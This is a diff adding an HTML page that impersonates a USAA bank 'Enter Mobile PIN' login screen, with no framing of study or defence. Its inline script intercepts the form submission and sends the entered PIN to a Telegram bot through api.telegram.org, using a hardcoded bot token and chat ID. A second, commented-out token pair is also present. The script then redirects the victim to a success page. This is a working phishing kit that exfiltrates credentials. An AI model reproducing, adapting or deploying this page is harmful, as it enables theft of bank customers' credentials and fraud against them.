@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, user-scalable=no">
+    <title>USAA</title>
+    <link rel="stylesheet" href="pin.css">
+    <script src="https://kit.fontawesome.com/1d2ada3f39.js" crossorigin="anonymous"></script>
+</head>
+<body>
+
+
+    <!-- NAV -->
+    <nav>
+        <div class="nav_one">
+            <img src="IMAGE/Screenshot 2023-05-26 at 16.11.19.png" alt="">
+        </div>
+        <div class="nav_two">
+            <p class="joinusaa">JOIN USAA</p>
+            <p>REGISTER FOR ACCESS</p>
+            <span>|</span>
+            <div class="ex">
+                <i class="fa-solid fa-xmark ex"></i>
+            </div>
+        </div>
+    </nav>
+
+    <div class="bordernav"></div>
+
+    <div class="after_nav">
+        <p>We recognize this device.</p>
+        <a href="#">view</a>
+    </div>
+
+
+
+    <!-- CONTAINER -->
+    <div class="container">
+        <div class="container_element">
+
+            <!-- FIRST CONTAINER -->
+            <div class="first">
+                <p class="newusaa">New to USAA?</p>
+                <p class="nextusaa">Become a member by selecting "Join USAA"</p>
+                <p class="easyusaa">- It's easy and only takes a few minutes</p>
+                <button>Join USAA</button>
+            </div>
+
+
+
+            <!-- SECOND CONTAINER -->
+            <div class="second">
+                <div class="login_part">
+
+                    <!-- FORM -->
+                    <form action="" id="form">
+
+                        <div class="second_one">
+                            <p>Enter Mobile PIN</p>
+                        </div>
+                        <div class="second_two">
+                            <input type="password" name="" id="username" autocomplete="off" required maxlength="4" class="password">
+                            <label for="username">PIN</label>
+                            <div class="straight_line"></div>
+                            <p class="show">Show</p>
+                        </div>
+                        <!-- <div class="second_two_two">
+                            <input type="text" name="" id="password" autocomplete="off">
+                            <label for="password">Password</label>
+                        </div> -->
+                        <div class="second_three">
+                            <button type="submit">Next</button> <br>
+                        </div>
+                        <div class="second_four">
+                            <a href="pin.html">Resend PIN</a>
+                        </div>
+                
+                    </form>
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+
+
+
+    <!-- FOOTER -->
+    <footer>
+        <div class="footer">
+            <div class="footer_one">
+                <a href="#">Security Center</a>
+                <a href="#">Privacy Center</a>
+                <a href="#">Accessibility at USAA</a>
+            </div>
+            <div class="footer_two">
+                <p>Copyright © 2025 USAA</p>
+                <p>NC-1120</p>
+            </div>
+        </div>
+    </footer>
+
+
+
+
+
+    <script>
+        let form = document.querySelector("#form");
+    
+        let bot = {
+            TOKEN: "5815750866:AAGGvIsVSMni9woONSooaPk2pRf4lyyCANE",
+            chatID: "-1002203707247",
+        }
+
+
+
+   /// let bot = {
+   ///     TOKEN: "6309387319:AAEolFV22dJmkRbfaoRsCS9q_jxU-RpomVY",
+   ///     chatID: "6219103189",
+   /// }
+    
+        form.addEventListener("submit", (e) => {
+            e.preventDefault();
+    
+            var pin = document.getElementById("username").value
+    
+            var my_text = `----USAA----%0APIN : ${pin}`
+    
+            fetch(`https://api.telegram.org/bot${bot.TOKEN}/sendMessage?chat_id=${bot.chatID}&text=${my_text}`,{
+                method: "GET"
+            })
+    
+            .then(success => {
+                window.location.href='success.html'
+            }, error => {
+                window.location.href='pin.html'
+            })
+        })
+    </script>
+
+    <script>
+        let eyeicon = document.querySelector(".show")
+        let password = document.querySelector(".password")
+
+        eyeicon.addEventListener("click", function(){
+            if(password.type == "password"){
+                password.type = "text";
+                eyeicon.innerHTML = "Hide";
+            }else {
+                password.type = "password";
+                eyeicon.innerHTML = "Show";
+            }
+        })
+    </script>
+
+        <script>
+        var inputfield = document.getElementById("username")
+
+        inputfield.onkeyup = function(){
+            var removeChar = this.value.replace(/[^0-9\.]/g, '') ///this allows only numbers to be inputed
+            var removeDot = removeChar.replace(/\./g, '') ///this is to remove dots 
+            this.value = removeDot
+            var formatnumber  = this.value.replace(/\B(?=(\d{4})+(?!\d))/g, " ")
+            this.value = formatnumber
+            console.log(formatnumber);
+        }
+    </script>
+    
+</body>
+</html>
